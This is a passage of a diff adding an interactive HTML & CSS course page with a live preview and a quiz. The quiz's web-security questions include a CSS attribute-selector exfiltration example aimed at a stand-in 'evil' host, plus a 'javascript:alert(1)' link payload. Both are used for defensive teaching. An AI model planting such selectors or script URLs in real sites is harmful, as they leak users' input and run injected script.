@@ -1,0 +1,551 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HTML &amp; CSS Lab — Learn by Rendering It</title>
+<meta name="description" content="An interactive HTML & CSS course with a real live preview: structure, styling, layout, then the security side. Part of the G.M.I programming-languages series.">
+<style>
+:root{
+  --bg:#fff4ec; --panel:#fffaf6; --ink:#2a1a10; --muted:#8a6a52; --line:#f4ddc9;
+  --accent:#e8551f; --accent2:#f59e0b; --good:#15a34a; --bad:#e11d48; --warn:#d97706;
+  --code-bg:#241408; --code-ink:#f4e4d6; --code-key:#ffb27a; --code-str:#b7e08a; --code-num:#ffd27c; --code-com:#a8805f;
+  --radius:14px; --shadow:0 6px 24px rgba(120,60,10,.12);
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#1a0f08; --panel:#241509; --ink:#f6e7da; --muted:#c09a7e; --line:#402815;
+    --accent:#ff6a33; --accent2:#f59e0b; --code-bg:#140b04; --shadow:0 6px 24px rgba(0,0,0,.5);
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#1a0f08; --panel:#241509; --ink:#f6e7da; --muted:#c09a7e; --line:#402815;
+  --accent:#ff6a33; --accent2:#f59e0b; --code-bg:#140b04; --shadow:0 6px 24px rgba(0,0,0,.5);
+}
+*{box-sizing:border-box}
+html,body{margin:0;height:100%}
+body{background:var(--bg);color:var(--ink);font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;display:flex;flex-direction:column}
+code,pre,.mono{font-family:"SF Mono",ui-monospace,"JetBrains Mono",Menlo,Consolas,monospace}
+a{color:var(--accent);text-decoration:none}
+.hidden{display:none !important}
+header{display:flex;align-items:center;gap:14px;padding:12px 18px;background:var(--panel);border-bottom:1px solid var(--line);position:sticky;top:0;z-index:30}
+.logo{display:flex;align-items:center;gap:10px;font-weight:800;letter-spacing:.3px}
+.logo .mark{width:30px;height:30px;border-radius:8px;background:linear-gradient(135deg,#ff6a33,#c0341a);display:grid;place-items:center;color:#fff;font-weight:800;font-size:12px}
+.logo small{display:block;font-weight:500;color:var(--muted);font-size:11px;letter-spacing:.5px}
+header .spacer{flex:1}
+.progresswrap{display:flex;align-items:center;gap:10px;min-width:180px}
+.progressbar{flex:1;height:8px;background:var(--line);border-radius:6px;overflow:hidden}
+.progressbar>span{display:block;height:100%;width:0;background:linear-gradient(90deg,var(--accent),var(--accent2));transition:width .4s ease}
+.btn{border:1px solid var(--line);background:var(--panel);color:var(--ink);padding:8px 12px;border-radius:9px;cursor:pointer;font-size:13px;font-weight:600}
+.btn:hover{border-color:var(--accent)}
+.btn.primary{background:var(--accent);color:#fff;border-color:var(--accent)}
+.btn.primary:hover{filter:brightness(1.05)}
+.btn.sm{padding:5px 9px;font-size:12px}
+.btn:disabled{opacity:.75;cursor:default}
+.btn.qopt:hover:not(:disabled){border-color:var(--accent);background:var(--bg)}
+.shell{flex:1;display:flex;min-height:0}
+nav.side{width:290px;flex-shrink:0;background:var(--panel);border-right:1px solid var(--line);overflow:auto;padding:14px 10px}
+.side .part{font-size:11px;text-transform:uppercase;letter-spacing:1.2px;color:var(--muted);margin:16px 10px 6px;font-weight:800}
+.side .mod{font-size:12px;color:var(--muted);margin:10px 10px 2px;font-weight:700}
+.side a.lesson{display:flex;align-items:center;gap:8px;padding:7px 10px;border-radius:8px;color:var(--ink);cursor:pointer;font-size:13.5px}
+.side a.lesson:hover{background:var(--bg)}
+.side a.lesson.active{background:color-mix(in srgb,var(--accent) 14%,transparent);color:var(--accent);font-weight:700}
+.side a.lesson .tick{width:16px;height:16px;border-radius:50%;border:2px solid var(--line);flex-shrink:0;display:grid;place-items:center;font-size:10px}
+.side a.lesson.done .tick{background:var(--good);border-color:var(--good);color:#fff}
+main{flex:1;min-width:0;display:flex;flex-direction:column}
+.content{flex:1;overflow:auto;padding:30px 40px 60px;max-width:860px;width:100%;margin:0 auto}
+.lesson-head .crumb{color:var(--muted);font-size:12px;text-transform:uppercase;letter-spacing:1px;font-weight:700}
+.lesson-head h1{font-size:28px;margin:6px 0 4px}
+.lesson-body h2{font-size:19px;margin:26px 0 8px}
+.lesson-body h3{font-size:15px;margin:18px 0 6px;color:var(--muted);text-transform:uppercase;letter-spacing:.5px}
+.lesson-body p{margin:10px 0}
+.lesson-body ul,.lesson-body ol{margin:10px 0 10px 22px}
+.lesson-body li{margin:4px 0}
+.lesson-body code{background:color-mix(in srgb,var(--accent) 12%,transparent);color:var(--accent);padding:1px 6px;border-radius:6px;font-size:13px}
+.note{border-left:3px solid var(--accent2);background:color-mix(in srgb,var(--accent2) 10%,transparent);padding:10px 14px;border-radius:8px;margin:14px 0}
+.note.warn{border-color:var(--warn);background:color-mix(in srgb,var(--warn) 10%,transparent)}
+.note.bad{border-color:var(--bad);background:color-mix(in srgb,var(--bad) 9%,transparent)}
+.note b{color:var(--ink)}
+.kbd{display:inline-block;border:1px solid var(--line);border-bottom-width:2px;border-radius:6px;padding:0 6px;font-size:12px;background:var(--panel)}
+table.tbl{border-collapse:collapse;width:100%;margin:12px 0;font-size:13px}
+table.tbl th,table.tbl td{border:1px solid var(--line);padding:6px 10px;text-align:left}
+table.tbl th{background:var(--bg);font-weight:700}
+.codeblock{background:var(--code-bg);border-radius:12px;margin:14px 0;overflow:hidden;box-shadow:var(--shadow)}
+.codeblock .cbhead{display:flex;align-items:center;gap:8px;padding:8px 12px;border-bottom:1px solid rgba(255,255,255,.06)}
+.codeblock .cbhead .t{color:#d2a98c;font-size:11px;letter-spacing:1px;text-transform:uppercase;font-weight:700}
+.codeblock pre{margin:0;padding:14px 16px;color:var(--code-ink);font-size:13px;line-height:1.7;overflow:auto;white-space:pre}
+.tok-key{color:var(--code-key);font-weight:600}.tok-str{color:var(--code-str)}.tok-num{color:var(--code-num)}.tok-com{color:var(--code-com);font-style:italic}
+.exercise{border:1px solid var(--line);border-radius:14px;padding:16px 18px;margin:22px 0;background:var(--panel)}
+.exercise h3{margin:0 0 6px;color:var(--accent);text-transform:none;letter-spacing:0;font-size:15px}
+.exercise textarea{width:100%;min-height:92px;background:var(--code-bg);color:var(--code-ink);border:1px solid var(--line);border-radius:10px;padding:12px;font-family:"SF Mono",ui-monospace,monospace;font-size:13px;resize:vertical}
+.exercise .row{display:flex;gap:8px;margin-top:10px;flex-wrap:wrap;align-items:center}
+.verdict{font-weight:700;font-size:13px}
+.verdict.ok{color:var(--good)}.verdict.no{color:var(--bad)}
+.exframe{width:100%;height:150px;border:1px solid var(--line);border-radius:10px;background:#fff;margin-top:10px}
+.lesson-nav{display:flex;justify-content:space-between;margin-top:40px;gap:10px}
+.termtoggle{position:fixed;right:0;top:50%;transform:translateY(-50%);z-index:44;background:linear-gradient(180deg,var(--accent),var(--accent2));color:#fff;border:0;border-radius:12px 0 0 12px;padding:16px 9px;cursor:pointer;font-weight:800;font-size:12px;writing-mode:vertical-rl;letter-spacing:2px;text-transform:uppercase;box-shadow:-5px 0 18px rgba(120,60,10,.22)}
+.termtoggle:hover{filter:brightness(1.08);padding-right:12px}
+.termbackdrop{position:fixed;inset:0;background:rgba(30,15,8,.4);z-index:45;opacity:0;visibility:hidden;transition:opacity .2s}
+.termbackdrop.show{opacity:1;visibility:visible}
+.termpanel{position:fixed;top:0;right:0;bottom:0;width:480px;max-width:94vw;background:var(--panel);border-left:1px solid var(--line);box-shadow:-12px 0 34px rgba(40,20,8,.2);display:flex;flex-direction:column;transform:translateX(102%);transition:transform .3s cubic-bezier(.4,0,.2,1);z-index:46}
+.termpanel.open{transform:none}
+.termpanel .thead{display:flex;align-items:center;gap:8px;padding:13px 16px;border-bottom:1px solid var(--line);background:linear-gradient(90deg,color-mix(in srgb,var(--accent) 10%,transparent),transparent)}
+.termpanel .thead .title{font-weight:800;font-size:14px;letter-spacing:.3px}
+.termpanel .thead .title b{color:var(--accent2)}
+.termpanel .editor{display:flex;flex-direction:column;border-bottom:1px solid var(--line)}
+.termpanel .editor textarea{height:180px;border:0;background:var(--code-bg);color:var(--code-ink);padding:12px 14px;font-family:"SF Mono",ui-monospace,monospace;font-size:13px;resize:vertical;outline:none}
+.termpanel .editbar{display:flex;gap:8px;padding:9px 12px;align-items:center;flex-wrap:wrap}
+.termpanel .result{flex:1;overflow:hidden;padding:10px 12px;display:flex;flex-direction:column}
+.termpanel .result iframe{flex:1;width:100%;border:1px solid var(--line);border-radius:8px;background:#fff}
+main{transition:margin-right .3s cubic-bezier(.4,0,.2,1)}
+@media (min-width:1101px){ body.term-open main{margin-right:480px} }
+.previewlabel{font-size:11px;color:var(--muted);margin-bottom:6px;text-transform:uppercase;letter-spacing:1px;font-weight:700}
+.quickref{display:flex;flex-wrap:wrap;gap:6px;padding:8px 14px;border-bottom:1px solid var(--line);background:var(--bg)}
+.quickref .chip{font-size:11px;border:1px solid var(--line);border-radius:20px;padding:3px 10px;background:var(--panel);cursor:pointer}
+.quickref .chip:hover{border-color:var(--accent)}
+.quickref .chip b{color:var(--accent)}
+@media (max-width:900px){
+  nav.side{position:fixed;left:0;top:55px;bottom:0;z-index:40;transform:translateX(-100%);transition:transform .25s}
+  nav.side.open{transform:none}
+  .content{padding:20px 16px 50px}
+}
+.menu-btn{display:none}
+@media (max-width:900px){.menu-btn{display:inline-block}}
+</style>
+</head>
+<body>
+
+<header>
+  <button class="btn sm menu-btn" onclick="document.querySelector('nav.side').classList.toggle('open')">☰</button>
+  <div class="logo"><span class="mark">&lt;/&gt;</span><div>HTML&nbsp;&amp;&nbsp;CSS&nbsp;Lab<small>learn by rendering it · G.M.I</small></div></div>
+  <a class="btn sm" href="index.html" title="Back to all languages" style="text-decoration:none">← All labs</a>
+  <div class="spacer"></div>
+  <div class="progresswrap"><div class="progressbar"><span id="progfill"></span></div><small id="progtxt" style="color:var(--muted)">0%</small></div>
+  <button class="btn sm" id="themebtn" title="Toggle theme">◐</button>
+</header>
+
+<div class="shell">
+  <nav class="side" id="side"></nav>
+  <main>
+    <div class="content" id="content"></div>
+    <button class="termtoggle" id="termtoggle" onclick="openTerm()">▦ Live Preview</button>
+    <div class="termbackdrop" id="termbackdrop" onclick="closeTerm()"></div>
+    <aside class="termpanel" id="termpanel" aria-label="Live preview">
+      <div class="thead">
+        <span class="title">Live <b>Preview</b></span>
+        <div class="spacer" style="flex:1"></div>
+        <button class="btn sm" onclick="document.getElementById('htmlinput').value='';renderConsole();" title="Clear">↺ Clear</button>
+        <button class="btn sm" onclick="closeTerm()" title="Close">✕</button>
+      </div>
+      <div class="quickref" id="quickref"></div>
+      <div class="editor">
+        <textarea id="htmlinput" spellcheck="false" placeholder="&lt;h1 style='color:tomato'&gt;Hello&lt;/h1&gt;"></textarea>
+        <div class="editbar">
+          <button class="btn primary sm" onclick="renderConsole()">► Render</button>
+          <small style="color:var(--muted)">Renders live — <span class="kbd">Ctrl/⌘+Enter</span></small>
+        </div>
+      </div>
+      <div class="result">
+        <div class="previewlabel">Rendered output</div>
+        <iframe id="preview" sandbox="allow-same-origin" title="preview"></iframe>
+      </div>
+    </aside>
+  </main>
+</div>
+
+<script>
+/* ---------- helpers ---------- */
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function escA(s){return esc(s).replace(/"/g,'&quot;');}
+function hl(code){
+  var s=esc(code);
+  var re=/(&lt;!--[\s\S]*?--&gt;|\/\*[\s\S]*?\*\/)|("[^"]*"|'[^']*')|(&lt;\/?[a-zA-Z][\w-]*)/g;
+  var out='',last=0,m;
+  while((m=re.exec(s))){
+    out+=s.slice(last,m.index);
+    if(m[1])out+='<span class="tok-com">'+m[1]+'</span>';
+    else if(m[2])out+='<span class="tok-str">'+m[2]+'</span>';
+    else if(m[3]){var mm=m[3].match(/^(&lt;\/?)([a-zA-Z][\w-]*)$/);out+=mm[1]+'<span class="tok-key">'+mm[2]+'</span>';}
+    last=re.lastIndex;
+  }
+  out+=s.slice(last);
+  return out;
+}
+function fullDoc(code){
+  if(/<html[\s>]/i.test(code))return code;
+  return '<!doctype html><html><head><meta charset="utf-8"><style>body{font-family:system-ui,-apple-system,sans-serif;padding:14px;color:#1a1a1a;background:#fff;line-height:1.5}</style></head><body>'+code+'</body></html>';
+}
+
+/* ---------- code block ---------- */
+function codeblock(code,title){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'html')+'</span><div class="spacer" style="flex:1"></div>'
+    +'<button class="btn sm" onclick="sendToPreview(this)" data-code="'+escA(code)+'">► Render in preview</button></div>'
+    +'<pre>'+hl(code)+'</pre></div>';
+}
+function sendToPreview(btn){
+  document.getElementById('htmlinput').value=btn.getAttribute('data-code');
+  openTerm();renderConsole();
+}
+function staticblock(code,title,label){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'html')+'</span><div class="spacer" style="flex:1"></div>'
+    +'<span class="t" style="opacity:.6">'+(label||'illustrative')+'</span></div>'
+    +'<pre>'+hl(code)+'</pre></div>';
+}
+
+/* ---------- render ---------- */
+var CUR=0;
+function renderSide(){
+  var el=document.getElementById('side');var h='';var part=null,mod=null;
+  LESSONS.forEach(function(L,i){
+    if(L.part!==part){part=L.part;h+='<div class="part">'+esc(part)+'</div>';mod=null;}
+    if(L.module!==mod){mod=L.module;h+='<div class="mod">'+esc(mod)+'</div>';}
+    var done=isDone(i)?' done':'';var active=i===CUR?' active':'';
+    h+='<a class="lesson'+done+active+'" onclick="go('+i+')"><span class="tick"'+(L.ref?' style="border:0;font-size:12px"':'')+'>'+(L.ref?'📘':(isDone(i)?'✓':''))+'</span>'+esc(L.title)+'</a>';
+  });
+  el.innerHTML=h;
+}
+function renderLesson(){
+  var L=LESSONS[CUR];
+  var h='<div class="lesson-head"><div class="crumb">'+esc(L.part)+' · '+esc(L.module)+'</div><h1>'+esc(L.title)+'</h1></div>';
+  h+='<div class="lesson-body">'+L.body+'</div>';
+  if(L.exercise){
+    var ex=L.exercise;
+    h+='<div class="exercise"><h3>✎ Your turn</h3><p>'+ex.prompt+'</p>'
+      +'<textarea id="exin" spellcheck="false">'+esc(ex.starter||'')+'</textarea>'
+      +'<div class="row"><button class="btn primary sm" onclick="checkExercise()">Check answer</button>'
+      +'<button class="btn sm" onclick="runExercise()">Render it</button>'
+      +(ex.hint?'<button class="btn sm" onclick="document.getElementById(\'hint\').classList.toggle(\'hidden\')">Hint</button>':'')
+      +'<button class="btn sm" onclick="document.getElementById(\'exin\').value=this.getAttribute(\'data-s\');" data-s="'+escA(ex.solution)+'">Reveal solution</button>'
+      +'<span class="verdict" id="exverdict"></span></div>'
+      +(ex.hint?'<div id="hint" class="note hidden" style="margin-top:10px">'+ex.hint+'</div>':'')
+      +'<iframe id="exframe" class="exframe" sandbox="allow-same-origin" title="your output"></iframe></div>';
+  }
+  var isLast=CUR===LESSONS.length-1;
+  var nextBtn=isLast?'':'<button class="btn" onclick="go('+(CUR+1)+')">Next →</button>';
+  var navRight='';
+  if(L.ref||L.exercise||L.id==='quiz'){navRight=nextBtn;}
+  else{navRight=(isDone(CUR)?'<button class="btn" disabled>✓ Completed</button>':'<button class="btn primary" onclick="markRead()">Mark as done ✓</button>')+(nextBtn?' '+nextBtn:'');}
+  h+='<div class="lesson-nav"><button class="btn" onclick="go('+(CUR-1)+')" '+(CUR===0?'disabled':'')+'>← Previous</button><div style="display:flex;gap:8px;align-items:center">'+navRight+'</div></div>';
+  document.getElementById('content').innerHTML=h;
+  document.getElementById('content').scrollTop=0;
+  if(L.exercise)document.getElementById('exframe').srcdoc=fullDoc(L.exercise.starter||'');
+  if(L.onRender)L.onRender();
+}
+function go(i){if(i<0||i>=LESSONS.length)return;CUR=i;renderSide();renderLesson();if(window.innerWidth<=900)document.querySelector('nav.side').classList.remove('open');}
+function markRead(){setDone(CUR);renderLesson();}
+
+/* ---------- exercise ---------- */
+function runExercise(){document.getElementById('exframe').srcdoc=fullDoc(document.getElementById('exin').value);}
+function checkExercise(){
+  var ex=LESSONS[CUR].exercise,code=document.getElementById('exin').value;
+  var f=document.getElementById('exframe');
+  f.onload=function(){
+    f.onload=null;
+    var ok=false;
+    try{ok=ex.test(f.contentDocument,f.contentWindow);}catch(e){ok=false;}
+    var v=document.getElementById('exverdict');
+    if(ok){v.className='verdict ok';v.textContent='✓ correct!';setDone(CUR);renderSide();updateProgress();}
+    else{v.className='verdict no';v.textContent='✗ not quite — check the hint and try again.';}
+  };
+  f.srcdoc=fullDoc(code);
+}
+
+/* ---------- live preview ---------- */
+function renderConsole(){document.getElementById('preview').srcdoc=fullDoc(document.getElementById('htmlinput').value);}
+function openTerm(){document.getElementById('termpanel').classList.add('open');document.body.classList.add('term-open');if(window.innerWidth<=1100)document.getElementById('termbackdrop').classList.add('show');var i=document.getElementById('htmlinput');if(i)i.focus();}
+function closeTerm(){document.getElementById('termpanel').classList.remove('open');document.body.classList.remove('term-open');document.getElementById('termbackdrop').classList.remove('show');}
+var QUICK=[['heading','<h1 style="color:tomato">Hello</h1>'],['button','<button style="padding:8px 14px;border-radius:8px;border:0;background:#e8551f;color:#fff">Click</button>'],['flex','<div style="display:flex;gap:8px"><div style="background:#fed;padding:12px">A</div><div style="background:#fcb;padding:12px">B</div></div>'],['grid','<div style="display:grid;grid-template-columns:1fr 1fr;gap:8px"><div style="background:#fed;padding:12px">1</div><div style="background:#fcb;padding:12px">2</div></div>'],['card','<div style="border:1px solid #eee;border-radius:12px;padding:16px;box-shadow:0 4px 14px rgba(0,0,0,.08);max-width:220px"><h3 style="margin:0 0 6px">Card</h3><p style="margin:0;color:#666">A little card.</p></div>']];
+function renderQuick(){document.getElementById('quickref').innerHTML=QUICK.map(function(q){return '<span class="chip" onclick="document.getElementById(\'htmlinput\').value=this.getAttribute(\'data-c\');renderConsole();" data-c="'+escA(q[1])+'"><b>'+esc(q[0])+'</b></span>';}).join('');}
+
+/* ---------- progress ---------- */
+var doneSet=new Set();
+function loadDone(){try{doneSet=new Set(JSON.parse(localStorage.getItem('htmllab_done')||'[]'));}catch(e){doneSet=new Set();}}
+function saveDone(){try{localStorage.setItem('htmllab_done',JSON.stringify(Array.from(doneSet)));}catch(e){}}
+function isDone(i){return doneSet.has(LESSONS[i].id);}
+function setDone(i){doneSet.add(LESSONS[i].id);saveDone();updateProgress();renderSide();}
+function updateProgress(){var total=LESSONS.filter(function(l){return !l.ref;}).length;var p=Math.round(100*doneSet.size/Math.max(1,total));document.getElementById('progfill').style.width=p+'%';document.getElementById('progtxt').textContent=p+'%';}
+
+/* ---------- theme ---------- */
+document.getElementById('themebtn').onclick=function(){var r=document.documentElement;var cur=r.getAttribute('data-theme');var next=cur==='dark'?'light':(cur==='light'?'dark':'dark');r.setAttribute('data-theme',next);try{localStorage.setItem('htmllab_theme',next);}catch(e){}};
+try{var t=localStorage.getItem('htmllab_theme');if(t)document.documentElement.setAttribute('data-theme',t);}catch(e){}
+document.addEventListener('keydown',function(e){if((e.ctrlKey||e.metaKey)&&e.key==='Enter'){if(document.activeElement&&document.activeElement.id==='exin')checkExercise();else renderConsole();}});
+
+/* ===================== QUIZ ===================== */
+var QUIZ=[
+ {s:"F",d:"Easy",q:"What does HTML stand for?",o:["HyperText Markup Language","High Text Machine Language","Hyperlink Text Mode Language","Home Tool Markup Language"],c:"HyperText Markup Language",e:"HTML structures web content with elements."},
+ {s:"F",d:"Easy",q:"Which tag makes the largest heading?",o:["<head>","<h6>","<h1>","<big>"],c:"<h1>",e:"<h1> is the top-level heading; <h6> is the smallest."},
+ {s:"F",d:"Easy",q:"Which element creates a hyperlink?",o:["<link>","<a>","<href>","<url>"],c:"<a>",e:"<a href='...'> is an anchor/hyperlink."},
+ {s:"F",d:"Easy",q:"CSS stands for...",o:["Computer Style Sheets","Cascading Style Sheets","Creative Styling System","Colorful Style Syntax"],c:"Cascading Style Sheets",e:"Cascading = rules combine and override by specificity/order."},
+ {s:"F",d:"Easy",q:"Which CSS property sets text color?",o:["font-color","text-color","color","fgcolor"],c:"color",e:"color sets the foreground/text color."},
+ {s:"F",d:"Easy",q:"Which attribute gives an image alternative text?",o:["title","alt","desc","caption"],c:"alt",e:"alt text aids accessibility and shows if the image fails."},
+ {s:"F",d:"Medium",q:"In CSS, '.box' selects elements with...",o:["tag box","id box","class box","attribute box"],c:"class box",e:". = class selector; # = id selector."},
+ {s:"F",d:"Medium",q:"The CSS box model order (inside → out) is...",o:["margin, border, padding, content","content, padding, border, margin","padding, content, margin, border","border, margin, content, padding"],c:"content, padding, border, margin",e:"Content, then padding, then border, then margin."},
+ {s:"F",d:"Medium",q:"display:flex is used for...",o:["grid layouts only","one-dimensional flexible layouts","hiding elements","animations"],c:"one-dimensional flexible layouts",e:"Flexbox lays items along one axis (row or column)."},
+ {s:"F",d:"Medium",q:"Which unit is relative to the root font size?",o:["px","rem","pt","cm"],c:"rem",e:"rem scales with the root <html> font-size; em scales with the parent."},
+ {s:"F",d:"Medium",q:"Which element is semantic for the main navigation?",o:["<div>","<nav>","<menu>","<section>"],c:"<nav>",e:"Semantic tags (<nav>, <header>, <main>, <footer>) convey meaning."},
+ {s:"F",d:"Medium",q:"A media query is used to...",o:["play audio","apply styles based on viewport/conditions","embed video","load fonts"],c:"apply styles based on viewport/conditions",e:"@media enables responsive design."},
+ {s:"F",d:"Hard",q:"Which selector has the highest specificity?",o:["a class .btn","an id #submit","a tag button","the universal *"],c:"an id #submit",e:"IDs beat classes beat tags; inline styles beat all; !important overrides."},
+ {s:"F",d:"Hard",q:"position: absolute positions an element relative to...",o:["the viewport always","its nearest positioned ancestor","its parent always","the document body always"],c:"its nearest positioned ancestor",e:"Relative to the closest ancestor with position != static (else the initial containing block)."},
+ {s:"F",d:"Hard",q:"In grid, 'grid-template-columns: 1fr 2fr' means...",o:["two equal columns","columns of 1px and 2px","the second column is twice the first","one column only"],c:"the second column is twice the first",e:"fr distributes free space proportionally."},
+ {s:"F",d:"Hard",q:"box-sizing: border-box changes the width to...",o:["exclude padding and border","include padding and border","ignore margins","double the width"],c:"include padding and border",e:"border-box makes width include padding+border — easier layouts."},
+ {s:"F",d:"Impossible",q:"Why might a child's margin-top 'escape' its parent (margin collapsing)?",o:["a browser bug","adjacent/parent vertical margins collapse into one","padding is zero","flex is on"],c:"adjacent/parent vertical margins collapse into one",e:"Give the parent padding/border or a BFC to stop collapse."},
+ {s:"F",d:"Impossible",q:"z-index only works on elements that are...",o:["inside a flex container","positioned (not static) or flex/grid items","images","absolutely sized"],c:"positioned (not static) or flex/grid items",e:"z-index needs a positioning context / stacking context."},
+ {s:"S",d:"Easy",q:"Rendering user text with innerHTML risks...",o:["slow pages","XSS (script injection)","broken CSS","nothing"],c:"XSS (script injection)",e:"HTML injection can execute script; escape or use textContent."},
+ {s:"S",d:"Easy",q:"A link with target='_blank' should also include...",o:["rel='noopener'","download","referrer","async"],c:"rel='noopener'",e:"Without it, the new page can access window.opener (reverse tabnabbing)."},
+ {s:"S",d:"Easy",q:"To embed untrusted content safely, an <iframe> should use...",o:["the loading attribute","the sandbox attribute","a big width","autoplay"],c:"the sandbox attribute",e:"sandbox restricts scripts, forms, popups, and same-origin access."},
+ {s:"S",d:"Medium",q:"A href of 'javascript:alert(1)' is dangerous because...",o:["it is slow","clicking it executes script","it breaks CSS","it is invalid HTML"],c:"clicking it executes script",e:"Validate URL schemes — allow http/https/mailto, reject javascript:."},
+ {s:"S",d:"Medium",q:"Clickjacking is mitigated with...",o:["bigger buttons","X-Frame-Options / CSP frame-ancestors","alt text","minified CSS"],c:"X-Frame-Options / CSP frame-ancestors",e:"They stop your page being framed by a malicious site overlay."},
+ {s:"S",d:"Medium",q:"A strong Content-Security-Policy mainly defends against...",o:["slow loads","XSS by restricting script sources","bad fonts","layout shift"],c:"XSS by restricting script sources",e:"CSP blocks inline/injected scripts from running."},
+ {s:"S",d:"Hard",q:"CSS can exfiltrate data (e.g. input values) via...",o:["z-index","attribute selectors + background-image requests","flexbox","@font-face only"],c:"attribute selectors + background-image requests",e:"Selectors like input[value^='a']{background:url(//evil/a)} leak characters; a reason to sandbox untrusted CSS."},
+ {s:"S",d:"Hard",q:"Escaping output means converting < > & \" into...",o:["uppercase","HTML entities (&lt; &gt; &amp; &quot;)","base64","URL encoding"],c:"HTML entities (&lt; &gt; &amp; &quot;)",e:"Entity-encoding stops the browser parsing user text as markup."},
+ {s:"S",d:"Impossible",q:"'DOM clobbering' abuses which fact?",o:["CSS is global","named HTML elements (id/name) become properties on document/window","iframes are slow","fonts load async"],c:"named HTML elements (id/name) become properties on document/window",e:"An injected <a id='config'> can shadow a JS variable — defend with explicit checks and CSP."},
+ {s:"S",d:"Impossible",q:"Why is sanitizing HTML on the client alone insufficient?",o:["it is slow","the server must also validate; client controls are bypassable","CSS overrides it","browsers vary"],c:"the server must also validate; client controls are bypassable",e:"Never trust the client; sanitize/encode on the server and apply CSP in depth."},
+ {s:"F",d:"Easy",q:"Which element groups table rows?",o:["<row>","<tr>","<td> only","<table-row>"],c:"<tr>",e:"<tr> holds <th>/<td> cells inside a <table>."},
+ {s:"F",d:"Medium",q:"In CSS, which selector wins a conflict?",o:["tag (p)","class (.x)","id (#y)","they tie"],c:"id (#y)",e:"Specificity order: inline > id > class > tag."},
+ {s:"S",d:"Medium",q:"A strict Content-Security-Policy helps by...",o:["encrypting the page","blocking injected/inline scripts from executing","compressing assets","hiding the URL"],c:"blocking injected/inline scripts from executing",e:"CSP restricts which script sources run — defense-in-depth against XSS."},
+ {s:"S",d:"Hard",q:"Subresource Integrity (SRI) protects against...",o:["slow CDNs","a compromised third-party script serving malicious code","XSS in your own code","CSRF"],c:"a compromised third-party script serving malicious code",e:"The integrity hash makes the browser reject a tampered file."},
+ {s:"S",d:"Hard",q:"The main defenses against CSRF are...",o:["HTTPS alone","anti-CSRF tokens + SameSite cookies","a longer password","minifying JS"],c:"anti-CSRF tokens + SameSite cookies",e:"A secret token the attacker can't guess, plus cookies that don't ride cross-site requests."}
+];
+var SECNAME={F:"HTML & CSS",S:"Web Security"};
+var DCOLOR={Easy:"var(--good)",Medium:"var(--accent2)",Hard:"var(--warn)",Impossible:"var(--bad)"};
+var TIERS=[["F","Easy"],["F","Medium"],["F","Hard"],["F","Impossible"],["S","Easy"],["S","Medium"],["S","Hard"],["S","Impossible"]];
+var QSEQ=[],QI=0,QFIRST=0,QTRIED=false;
+function qshuffle(a){for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function buildQuizSeq(){QSEQ=[];TIERS.forEach(function(t){var g=QUIZ.filter(function(q){return q.s===t[0]&&q.d===t[1];});qshuffle(g);g.forEach(function(q){QSEQ.push(q);});});QI=0;QFIRST=0;}
+function renderQuizStep(){
+  var host=document.getElementById("quizbox");if(!host)return;
+  if(QI>=QSEQ.length){
+    var pct=Math.round(100*QFIRST/QSEQ.length);
+    host.innerHTML='<div class="note" style="text-align:center;font-size:16px"><div style="font-size:40px">\u{1F3C6}</div><b>Complete — all '+QSEQ.length+' questions solved.</b><br>First-try correct: <b>'+QFIRST+' / '+QSEQ.length+' ('+pct+'%)</b><br><small style="color:var(--muted)">'+(pct>=80?"Excellent command of HTML & CSS.":pct>=60?"Strong — review the few that tripped you.":"Good persistence — revisit the lessons and run it again.")+'</small><div style="margin-top:14px"><button class="btn primary" onclick="buildQuizSeq();renderQuizStep();">↺ Restart quiz</button></div></div>';
+    setDone(CUR);renderSide();return;
+  }
+  var q=QSEQ[QI];QTRIED=false;
+  var opts=qshuffle(q.o.slice());
+  var pct=Math.round(100*QI/QSEQ.length);
+  host.innerHTML=
+    '<div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap"><small style="color:var(--muted);font-weight:700">Question '+(QI+1)+' of '+QSEQ.length+'</small>'
+    +'<span class="chip" style="font-size:11px;border:1px solid '+DCOLOR[q.d]+';border-radius:20px;padding:3px 10px"><b style="color:'+DCOLOR[q.d]+'">'+SECNAME[q.s]+'</b> &middot; <span style="color:'+DCOLOR[q.d]+'">'+q.d+'</span></span></div>'
+    +'<div class="progressbar" style="margin-bottom:18px"><span style="width:'+pct+'%"></span></div>'
+    +'<div class="exercise"><div style="font-size:16px;font-weight:600;margin-bottom:14px">'+esc(q.q)+'</div>'
+    +'<div id="qopts">'+opts.map(function(o){return '<button class="btn qopt" style="display:block;width:100%;text-align:left;margin:7px 0;padding:11px 14px" onclick="answerQuiz(this)" data-v="'+escA(o)+'">'+esc(o)+'</button>';}).join("")
+    +'</div><div id="qfeedback" style="margin-top:12px;min-height:20px"></div><div id="qnext" style="margin-top:12px"></div></div>';
+}
+function answerQuiz(btn){
+  var q=QSEQ[QI],chosen=btn.getAttribute("data-v"),fb=document.getElementById("qfeedback");
+  if(chosen===q.c){
+    btn.style.borderColor="var(--good)";btn.style.background="color-mix(in srgb,var(--good) 15%,transparent)";
+    if(!QTRIED)QFIRST++;
+    var bs=document.querySelectorAll("#qopts button");for(var i=0;i<bs.length;i++)bs[i].disabled=true;
+    fb.innerHTML='<span class="verdict ok">✓ Correct'+(QTRIED?"":" — first try!")+'</span> '+esc(q.e);
+    document.getElementById("qnext").innerHTML='<button class="btn primary" onclick="QI++;renderQuizStep();">'+(QI===QSEQ.length-1?"Finish ✓":"Next question →")+'</button>';
+  }else{
+    QTRIED=true;btn.style.borderColor="var(--bad)";btn.style.background="color-mix(in srgb,var(--bad) 12%,transparent)";btn.disabled=true;
+    fb.innerHTML='<span class="verdict no">✗ Not quite — try another answer.</span>';
+  }
+}
+
+/* ===================== LESSONS ===================== */
+function q1(doc,sel){return doc.querySelector(sel);}
+var LESSONS=[
